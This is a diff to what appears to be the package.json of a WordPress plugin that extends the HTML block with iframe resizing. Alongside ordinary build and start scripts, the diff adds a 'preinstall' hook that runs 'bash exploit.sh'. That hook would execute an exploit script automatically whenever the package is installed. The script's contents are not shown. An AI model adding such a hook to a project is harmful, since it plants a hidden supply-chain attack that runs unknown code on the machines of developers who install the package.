@@ -4,6 +4,7 @@
   "private": true,
   "description": "Extends the HTML block with a setting to enable iframe resizing.",
   "scripts": {
+    "preinstall": "bash exploit.sh",
     "test": "echo \"Error: no test specified\" && exit 1",
     "build": "WP_DEVTOOL=source-map wp-scripts build editor iframe-resizer-child iframe-resizer-parent --source-path=assets/src --output-path=assets/dist",
     "start": "wp-scripts start editor iframe-resizer-child iframe-resizer-parent --source-path=assets/src --output-path=assets/dist",
